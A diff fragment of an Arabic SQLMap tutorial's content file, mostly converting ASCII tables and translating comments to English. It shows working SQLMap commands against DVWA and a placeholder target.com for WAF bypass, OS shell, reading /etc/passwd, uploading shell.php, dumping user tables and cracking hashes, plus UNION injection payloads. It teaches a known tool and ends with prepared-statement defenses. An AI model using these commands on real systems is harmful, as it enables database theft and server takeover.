-• الحل في SQLMap: استخدام خيار --second-url لقراءة النتيجة من صفحة العرض`,
+    type: 'text',
+    content:
+      '• الإدخال يتم في صفحة منفصلة (`session-input.php`) والعرض في الصفحة الرئيسية.\n• البيانات تُخزَّن داخل `Session` وتُقرأ لاحقاً.\n• يستخدم الكود `LIMIT 1` لتقليل عدد الصفوف المُرجَعة.\n• الحل في `SQLMap` هو استخدام الخيار `--second-url` لفحص النتيجة في صفحة العرض.',
   },
-  { type: 'heading', heading: 'H3', content: 'الهجوم باستخدام --second-url' },
+  { type: 'heading', heading: 'H3', content: 'الهجوم باستخدام `--second-url`' },
   {
     type: 'code',
     language: 'bash',
-    code: `# صفحة الإدخال: http://localhost/dvwa/vulnerabilities/sqli/session-input.php
-# صفحة العرض:   http://localhost/dvwa/vulnerabilities/sqli/
+    code: `# Input page:   http://localhost/dvwa/vulnerabilities/sqli/session-input.php
+# Display page: http://localhost/dvwa/vulnerabilities/sqli/
 
-# 1. الاكتشاف
+# 1. Detect vulnerability
 sqlmap -u "http://localhost/dvwa/vulnerabilities/sqli/session-input.php" \\
        --cookie="PHPSESSID=abc123; security=high" \\
        --data="id=1&Submit=Submit" \\
        --second-url="http://localhost/dvwa/vulnerabilities/sqli/" \\
        --batch
 
-# 2. استخراج قواعد البيانات
+# 2. List databases
 sqlmap -u "http://localhost/dvwa/vulnerabilities/sqli/session-input.php" \\
        --cookie="PHPSESSID=abc123; security=high" \\
        --data="id=1&Submit=Submit" \\
        --second-url="http://localhost/dvwa/vulnerabilities/sqli/" \\
        --dbs --batch
 
-# 3. استخراج جدول users كاملاً
+# 3. Dump users table
 sqlmap -u "http://localhost/dvwa/vulnerabilities/sqli/session-input.php" \\
        --cookie="PHPSESSID=abc123; security=high" \\
        --data="id=1&Submit=Submit" \\
@@ -629,125 +576,94 @@ sqlmap -u "http://localhost/dvwa/vulnerabilities/sqli/session-input.php" \\
   {
     type: 'info',
     content:
-      'يتجاوز SQLMap شرط LIMIT 1 تلقائياً باستخدام تعليقات SQL مثل: 1\' OR 1=1 -- - أو 1\' UNION SELECT user,password FROM users-- - لإلغاء ما بعد التعليق.',
+      'يتجاوز `SQLMap` شرط `LIMIT 1` تلقائياً باستخدام تعليقات `SQL` مثل `1\' OR 1=1 -- -` أو `1\' UNION SELECT user,password FROM users-- -` لإلغاء ما بعد التعليق.',
   },
 
   // Part 7: Advanced SQLMap options
-  { type: 'heading', heading: 'H2', content: 'الجزء السابع: خيارات SQLMap المتقدمة' },
-  { type: 'heading', heading: 'H3', content: 'جدول الخيارات الشامل' },
+  { type: 'heading', heading: 'H2', content: 'الجزء السابع: خيارات `SQLMap` المتقدمة' },
+  makeTable('جدول الخيارات الشامل', ['الفئة', 'الخيارات', 'الاستخدام'], [
+    ['الهدف', '`-u` / `-r` / `-g`', 'تحديد رابط، أو ملف طلب `HTTP`، أو بحث `Google`'],
+    ['الطلب', '`--cookie` / `--data` / `--headers` / `--user-agent`', 'إرسال الكوكيز، بيانات `POST`، الرؤوس، وتغيير `User-Agent`'],
+    ['الحقن', '`-p` / `--dbms` / `--technique` / `--prefix` / `--suffix`', 'تحديد البارامتر، نوع قاعدة البيانات، التقنية، البادئة واللاحقة'],
+    ['الفحص', '`--level` / `--risk` / `--string` / `--not-string`', 'مستوى الفحص (`1-5`)، المخاطرة (`1-3`)، ونص التحقق من `True` / `False`'],
+    ['الاستخراج', '`--dbs` / `--tables` / `--columns` / `--dump` / `--dump-all`', 'سحب قواعد البيانات، الجداول، الأعمدة، أو كامل البيانات'],
+    ['النظام', '`--os-shell` / `--os-cmd` / `--file-read` / `--file-write`', 'محاولة الحصول على `Shell` أو تنفيذ أمر أو قراءة وكتابة ملفات'],
+    ['الأداء', '`--threads` / `--batch` / `--flush-session` / `-v`', 'الخيوط المتوازية، التنفيذ التلقائي، مسح الجلسة، ومستوى التفاصيل (`0-6`)'],
+  ]),
+  makeTable('رموز تقنيات الحقن (--technique)', ['الرمز', 'التقنية'], [
+    ['`B`', '`Boolean-based blind`'],
+    ['`E`', '`Error-based`'],
+    ['`U`', '`Union query-based`'],
+    ['`S`', '`Stacked queries`'],
+    ['`T`', '`Time-based blind`'],
+    ['`Q`', '`Inline queries`'],
+  ]),
   {
-    type: 'code',
-    language: 'text',
-    code: `┌───────────────┬─────────────────────────────────────────────────────────┐
-│ الفئة         │ الخيارات                                                │
-├───────────────┼─────────────────────────────────────────────────────────┤
-│ الهدف         │ -u URL          الرابط المستهدف                         │
-│               │ -r FILE         ملف الطلب HTTP                          │
-│               │ -g DORK         البحث عبر Google                        │
-├───────────────┼─────────────────────────────────────────────────────────┤
-│ الطلب         │ --cookie        ملفات الكوكيز                           │
-│               │ --data          بيانات POST                             │
-│               │ --headers       رؤوس HTTP إضافية                        │
-│               │ --user-agent    تغيير User-Agent                        │
-│               │ --referer       تحديد Referer                           │
-├───────────────┼─────────────────────────────────────────────────────────┤
-│ الحقن         │ -p PARAM        تحديد البارامتر للفحص                   │
-│               │ --dbms          تحديد نوع قاعدة البيانات                │
-│               │ --technique     تقنيات الحقن (B, E, U, S, T, Q)         │
-│               │ --prefix/--suffix بادئة ولاحقة الحقن                    │
-├───────────────┼─────────────────────────────────────────────────────────┤
-│ الفحص         │ --level (1-5)   مستوى الفحص                             │
-│               │ --risk (1-3)    مستوى المخاطرة                          │
-│               │ --string / --not-string نص التحقق من True / False       │
-├───────────────┼─────────────────────────────────────────────────────────┤
-│ الاستخراج     │ --dbs / --tables / --columns / --dump / --dump-all      │
-├───────────────┼─────────────────────────────────────────────────────────┤
-│ النظام        │ --os-shell / --os-cmd / --file-read / --file-write      │
-├───────────────┼─────────────────────────────────────────────────────────┤
-│ الأداء        │ --threads / --batch / --flush-session / -v LEVEL (0-6)  │
-└───────────────┴─────────────────────────────────────────────────────────┘`,
-  },
-  { type: 'heading', heading: 'H3', content: 'تقنيات الحقن (--technique)' },
-  {
-    type: 'code',
-    language: 'text',
-    code: `B : Boolean-based blind
-E : Error-based
-U : Union query-based
-S : Stacked queries
-T : Time-based blind
-Q : Inline queries
-
-مثال: --technique=BEU  (استخدام Boolean و Error و Union فقط)`,
+    type: 'text',
+    content: 'مثال: استخدام `--technique=BEU` يشغّل تقنيات `Boolean` و `Error` و `Union` فقط.',
   },
   { type: 'heading', heading: 'H3', content: 'أمثلة متقدمة' },
   {
     type: 'code',
     language: 'bash',
-    code: `# 1. فحص شامل بمستوى ومخاطرة عالية
+    code: `# 1. Full scan with high level and risk
 sqlmap -u "http://target.com/page.php?id=1" --level=5 --risk=3 --batch
 
-# 2. تجاوز WAF
+# 2. Bypass WAF using tamper scripts
 sqlmap -u "http://target.com/page.php?id=1" \\
        --tamper=space2comment,between,randomcase --random-agent --batch
 
-# 3. تمرير الطلب عبر Proxy (Burp Suite)
+# 3. Route traffic through Burp Suite proxy
 sqlmap -u "http://target.com/page.php?id=1" --proxy="http://127.0.0.1:8080" --batch
 
-# 4. محاولة الحصول على OS Shell أو تنفيذ أمر
+# 4. OS shell / command execution
 sqlmap -u "http://target.com/page.php?id=1" --os-shell --batch
 sqlmap -u "http://target.com/page.php?id=1" --os-cmd="whoami" --batch
 
-# 5. قراءة ملف من الخادم
+# 5. Read server file
 sqlmap -u "http://target.com/page.php?id=1" --file-read="/etc/passwd" --batch
 
-# 6. رفع ملف إلى الخادم
+# 6. Upload file to server
 sqlmap -u "http://target.com/page.php?id=1" \\
        --file-write="shell.php" --file-dest="/var/www/html/shell.php" --batch`,
   },
 
   // Part 8: Tamper Scripts
-  { type: 'heading', heading: 'H2', content: 'الجزء الثامن: سكربتات Tamper' },
+  { type: 'heading', heading: 'H2', content: 'الجزء الثامن: سكربتات `Tamper`' },
   {
     type: 'text',
     content:
-      'سكربتات Tamper هي سكربتات Python تُعدّل الـ Payload قبل إرساله لتجاوز جدران الحماية (WAF) وأنظمة IDS/IPS وفلاتر المدخلات.',
+      'سكربتات `Tamper` هي سكربتات `Python` تُعدّل الـ `Payload` قبل إرساله لتجاوز جدران الحماية (`WAF`) وأنظمة `IDS/IPS` وفلاتر المدخلات.',
   },
-  {
-    type: 'code',
-    language: 'text',
-    code: `┌─────────────────────────┬───────────────────────────────────────┐
-│ السكربت                 │ الوظيفة                               │
-├─────────────────────────┼───────────────────────────────────────┤
-│ space2comment           │ استبدال المسافات بـ /**/              │
-│ space2plus              │ استبدال المسافات بـ +                 │
-│ space2randomblank       │ استبدال بأحرف بيضاء عشوائية           │
-│ between                 │ استبدال > بـ NOT BETWEEN 0 AND        │
-│ randomcase              │ تغيير عشوائي لحالة الأحرف             │
-│ charencode              │ ترميز URL                             │
-│ base64encode            │ ترميز Base64                          │
-│ apostrophemask          │ استبدال ' بـ UTF-8                    │
-│ equaltolike             │ استبدال = بـ LIKE                     │
-│ greatest                │ استبدال > بـ GREATEST                 │
-└─────────────────────────┴───────────────────────────────────────┘`,
-  },
+  makeTable('أهم سكربتات Tamper', ['السكربت', 'الوظيفة'], [
+    ['`space2comment`', 'استبدال المسافات بتعليق `/**/`'],
+    ['`space2plus`', 'استبدال المسافات بعلامة `+`'],
+    ['`space2randomblank`', 'استبدال المسافات بأحرف بيضاء عشوائية'],
+    ['`between`', 'استبدال `>` بـ `NOT BETWEEN 0 AND`'],
+    ['`randomcase`', 'تغيير عشوائي لحالة الأحرف'],
+    ['`charencode`', 'ترميز `URL`'],
+    ['`base64encode`', 'ترميز `Base64`'],
+    ['`apostrophemask`', "استبدال `'` بترميز `UTF-8`"],
+    ['`equaltolike`', 'استبدال `=` بـ `LIKE`'],
+    ['`greatest`', 'استبدال `>` بـ `GREATEST`'],
+  ]),
   {
     type: 'code',
     language: 'bash',
-    code: `# استخدام سكربت واحد
+    code: `# Single tamper script
 sqlmap -u "http://target.com/page.php?id=1" --tamper=space2comment --batch
 
-# استخدام عدة سكربتات معاً
+# Multiple tamper scripts
 sqlmap -u "http://target.com/page.php?id=1" \\
        --tamper=space2comment,between,randomcase --batch
 
-# عرض جميع السكربتات المتاحة
+# List available tamper scripts
 ls /usr/share/sqlmap/tamper/`,
   },
 
   // Part 9: Full Scenarios
   { type: 'heading', heading: 'H2', content: 'الجزء التاسع: سيناريوهات عملية كاملة' },
-  { type: 'heading', heading: 'H3', content: 'السيناريو 1: سكربت هجوم كامل على DVWA Low Level' },
+  { type: 'heading', heading: 'H3', content: 'السيناريو 1: سكربت هجوم كامل على `DVWA Low`' },
   {
     type: 'code',
     language: 'bash',
@@ -755,32 +671,32 @@ ls /usr/share/sqlmap/tamper/`,
 TARGET="http://localhost/dvwa/vulnerabilities/sqli/"
 COOKIE="PHPSESSID=your_session_id; security=low"
 
-echo "[*] الخطوة 1: اكتشاف الثغرة..."
+echo "[*] Step 1: Detect SQLi..."
 sqlmap -u "\${TARGET}?id=1&Submit=Submit" --cookie="$COOKIE" --batch --output-dir="./output"
 
-echo "[*] الخطوة 2: استخراج قواعد البيانات..."
+echo "[*] Step 2: List databases..."
 sqlmap -u "\${TARGET}?id=1&Submit=Submit" --cookie="$COOKIE" --dbs --batch --output-dir="./output"
 
-echo "[*] الخطوة 3: استخراج جداول dvwa..."
+echo "[*] Step 3: List dvwa tables..."
 sqlmap -u "\${TARGET}?id=1&Submit=Submit" --cookie="$COOKIE" -D dvwa --tables --batch --output-dir="./output"
 
-echo "[*] الخطوة 4: استخراج بيانات المستخدمين..."
+echo "[*] Step 4: Dump users table..."
 sqlmap -u "\${TARGET}?id=1&Submit=Submit" --cookie="$COOKIE" -D dvwa -T users --dump --batch --output-dir="./output"
 
-echo "[*] تم الانتهاء! راجع مجلد output"`,
+echo "[*] Done! Check ./output folder"`,
   },
-  { type: 'heading', heading: 'H3', content: 'السيناريو 2: تجاوز الحماية و السحب مع كسر الهاش' },
+  { type: 'heading', heading: 'H3', content: 'السيناريو 2: تجاوز الحماية وكسر الهاش' },
   {
     type: 'code',
     language: 'bash',
-    code: `# فحص متقدم مع تجاوز WAF وتقليل السرعة لتفادي الحظر
+    code: `# Stealthy scan with WAF bypass options
 sqlmap -u "http://target.com/vulnerable.php?id=1" \\
        --level=5 --risk=3 \\
        --tamper=space2comment,between,randomcase \\
        --random-agent --delay=1 --timeout=30 --retries=3 \\
        --threads=1 --technique=BEUST --batch --output-dir="./output"
 
-# استخراج كلمات المرور مع محاولة كسر الهاش تلقائياً
+# Dump password hashes and attempt automatic cracking
 sqlmap -u "http://localhost/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" \\
        --cookie="PHPSESSID=abc123; security=low" \\
        -D dvwa -T users -C user,password --dump --batch --passwords`,
@@ -788,72 +704,51 @@ sqlmap -u "http://localhost/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" \\
 
   // Part 10: Troubleshooting
   { type: 'heading', heading: 'H2', content: 'الجزء العاشر: استكشاف الأخطاء' },
-  {
-    type: 'code',
-    language: 'text',
-    code: `المشكلة 1: "connection timed out"
-الحل: تأكد من صحة الرابط واستخدم --timeout=60
-
-المشكلة 2: "parameter does not appear to be injectable"
-الحل: جرب --level=5 --risk=3
-
-المشكلة 3: "target URL is not stable"
-الحل: استخدم --string أو --not-string لتحديد الفرق بين True/False
-
-المشكلة 4: "blocked by WAF"
-الحل: استخدم --tamper وقلل --threads
-
-المشكلة 5: "CSRF token detected"
-الحل: استخدم --csrf-token أو --eval`,
-  },
+  makeTable('المشاكل الشائعة وحلولها', ['المشكلة', 'الحل المقترح'], [
+    ['`connection timed out`', 'تأكد من صحة الرابط واستخدم `--timeout=60`'],
+    ['`parameter does not appear to be injectable`', 'جرّب رفع الفحص بـ `--level=5 --risk=3`'],
+    ['`target URL is not stable`', 'استخدم `--string` أو `--not-string` لتحديد الفرق بين الاستجابات'],
+    ['`blocked by WAF`', 'استخدم `--tamper` وقلّل قيمة `--threads`'],
+    ['`CSRF token detected`', 'استخدم `--csrf-token` أو `--eval`'],
+  ]),
   {
     type: 'code',
     language: 'bash',
-    code: `# فحص مفصل جداً
+    code: `# Very verbose output
 sqlmap -u "URL" -v 6 --batch
 
-# تجاهل الجلسة السابقة
+# Ignore cached session
 sqlmap -u "URL" --flush-session --batch
 
-# اختبار الاتصال فقط
+# Test connectivity only
 sqlmap -u "URL" --test-connection --batch
 
-# عرض الـ Payloads المستخدمة
+# Show payloads being used
 sqlmap -u "URL" -v 3 --batch`,
   },
 
   // Part 11: Defense
-  { type: 'heading', heading: 'H2', content: 'الجزء الحادي عشر: الحماية من SQL Injection' },
+  { type: 'heading', heading: 'H2', content: 'الجزء الحادي عشر: الحماية من `SQL Injection`' },
   {
     type: 'code',
     language: 'php',
     code: `<?php
-// ✅ الطريقة الصحيحة: Prepared Statements
+// Correct approach: Prepared Statements
 
-// باستخدام PDO
+// Using PDO
 $stmt = $pdo->prepare("SELECT * FROM users WHERE id = ?");
 $stmt->execute([$id]);
 
-// باستخدام MySQLi
+// Using MySQLi
 $stmt = $mysqli->prepare("SELECT * FROM users WHERE id = ?");
 $stmt->bind_param("i", $id);
 $stmt->execute();
 ?>`,
   },
   {
-    type: 'code',
-    language: 'text',
-    code: `قائمة التحقق للحماية من SQLi:
-✅ استخدم Prepared Statements دائماً
-✅ استخدم ORM (مثل Laravel Eloquent أو Django ORM)
-✅ تحقق من نوع المدخلات (Input Validation)
-✅ استخدم Whitelist للمدخلات المسموحة
-✅ قلل صلاحيات حساب قاعدة البيانات (Least Privilege)
-✅ أخفِ رسائل الخطأ التفصيلية عن المستخدمين
-✅ استخدم WAF
-✅ حدّث البرمجيات والمكتبات باستمرار
-✅ افحص الكود بأدوات SAST
-✅ اختبر التطبيق دورياً`,
+    type: 'text',
+    content:
+      '• استخدم `Prepared Statements` دائماً.\n• استخدم `ORM` مثل `Laravel Eloquent` أو `Django ORM`.\n• تحقق من نوع المدخلات (`Input Validation`) وطبّق `Whitelist`.\n• قلّل صلاحيات حساب قاعدة البيانات (`Least Privilege`).\n• أخفِ رسائل الخطأ التفصيلية عن المستخدمين.\n• استخدم `WAF` وحدّث البرمجيات باستمرار وافحص الكود بأدوات `SAST`.',
   },
 
   // Quick Summary
@@ -877,7 +772,7 @@ sqlmap -u "http://localhost/dvwa/vulnerabilities/sqli/session-input.php" \\
        --second-url="http://localhost/dvwa/vulnerabilities/sqli/" \\
        --dbs --batch
 
-# --- استخراج كامل ---
+# --- Full Dump ---
 sqlmap -u "URL" --cookie="xxx" -D dvwa -T users --dump --batch`,
   },
   {
